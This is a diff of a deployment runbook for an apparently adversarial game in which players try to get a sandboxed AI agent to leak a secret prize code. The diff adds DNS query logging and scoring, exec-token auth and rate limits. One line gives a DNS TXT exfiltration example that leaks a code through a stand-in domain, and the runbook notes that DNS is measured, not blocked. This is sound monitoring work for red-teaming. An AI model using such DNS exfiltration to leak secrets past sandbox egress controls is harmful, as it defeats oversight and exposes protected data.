@@ -64,6 +64,23 @@ docker exec -u 1000 <that name> curl -s -X POST https://httpbin.org/post -d hell
 
 **Check:** httpbin echoes `hello`, and `curl -N -H "Authorization: Bearer $SANDBOXD_TOKEN" http://$SANDBOX_PRIVATE:7070/egress` (from the control VM) shows an `egress` event for it. The same command in a real container must fail: it has no network.
 
+### DNS egress: the shipped decision is B (observability)
+
+The twin resolves everything through dnsmasq on the sandbox host, which recurses to real
+resolvers (1.1.1.1/8.8.8.8) by design — so a TXT exfil (`dig +short TXT <code>.t0.example`)
+leaves with no HTTP egress event. Shipped, host-side, with no sandbox image rebuild: `fakenet-dns`
+runs with `--log-queries` and the `fakenet-dns-tail` unit (`dns-tail.mjs`) posts each query to
+sandboxd's loopback egress ingest (`127.0.0.1:7071`) as a `method:'DNS'` record, so DNS names —
+twin codes included — surface in the event stream and count toward scoring.
+
+**Check (after step 4):** from a twin, `docker exec -u 1000 <twin> dig +short TXT foo.t0.example`; the
+`/egress` stream shows a `DNS` record for `foo.t0.example`.
+
+The known seam stays: DNS is measured, not blocked, and answers still come from real upstream
+resolvers. Option **A (containment)** — dnsmasq refuses recursion outside a fakenet allowlist —
+is the follow-up fix, non-trivial on gVisor mounts and deserving its own round of the step-2 and
+step-4 checks before it ships (a bad allowlist breaks every name the fake internet serves).
+
 ## 5. Write the control VM's env file
 
 Create `/etc/fools-gold/control.env` on the control VM, mode 600. Both services read it.
@@ -86,9 +103,15 @@ TRUST_PROXY=1
 AGENT_URL=http://127.0.0.1:8081
 SANDBOXD_URL=http://<SANDBOX_PRIVATE>:7070
 SANDBOXD_TOKEN=<same as .env and the sandbox host>
-# Leave EMPTY for now: the agent doesn't send it yet, so setting it makes every command fail
-# with 401. Caddy blocks /exec from outside instead (step 7).
-EXEC_TOKEN=
+# Ship the agent that sends the bearer header first (it's on main), then set this, then
+# restart: the reverse order makes every agent exec fail loudly with 401. Caddy's @exec
+# block stays in place either way (step 7).
+EXEC_TOKEN=<openssl rand -hex 24>
+# Capacity and rate limits for the shared venue IP — the note under this sample explains each.
+MAX_CONCURRENT=10
+CREATE_PAIR_TIMEOUT_MS=15000
+LIMIT_PER_IP_PER_HOUR=600
+LIMIT_CLAIMS_PER_MINUTE=15
 
 # agent (its defaults are 4600 and 4700, which don't match: set both)
 AGENT_PORT=8081
@@ -96,12 +119,15 @@ SWITCHBOARD_URL=http://127.0.0.1:8787
 VULTR_INFERENCE_KEY=...
 # The agent and judge models and the judge thresholds come from agent/config.json, not from env.
 
+
 # mission control: the five ops lines from ops/README.md, step 1
 ```
 
 Keep `REAL_PRIZE_CODE` somewhere safe and off every screen. It's the one secret the whole game is about.
 
 **Check:** `stat -c %a /etc/fools-gold/control.env` prints `600`.
+
+**Capacity and limits (the venue shares one IP and one fleet).** At the silent defaults a 10-phone burst refuses attempts (503): `MAX_CONCURRENT` defaults to 8 and sandboxd seeds `POOL_SIZE=4` pairs against a 10 s create timeout. The sample seats `MAX_CONCURRENT=10`, `CREATE_PAIR_TIMEOUT_MS=15000`, and — on the sandbox host, in `/etc/fools-gold/sandboxd.env` written by step 3's script — `POOL_SIZE=7` (14 gVisor containers; check the box's RAM before going higher). The venue also shares one address, so the per-IP defaults lock the whole room out: `LIMIT_PER_IP_PER_HOUR=600` (default 300, a 3600 s retry at the line) and `LIMIT_CLAIMS_PER_MINUTE=15` (default 10, headroom for the prize rush) pin the decision.
 
 ## 6. Install and ship the code to the control VM
 
@@ -248,6 +274,5 @@ From 14:30 the room plays against `main`. Ship only what you have tested end to 
 
 ## Known gaps to fix when there's time
 
-- **Exec token.** The agent should send `Authorization: Bearer $EXEC_TOKEN` on `/exec` (agent's `src/tools.mjs`). Once it does, set `EXEC_TOKEN` and keep Caddy's block anyway.
 - **Page channel.** The real sandbox has no network, so the agent's first `curl` on a page attempt switches it straight away. `HANDOFF.md` has the proposed fix.
 - **Two `destroy` events.** The switchboard sends one for twin and one for real. The replay should wait for both.
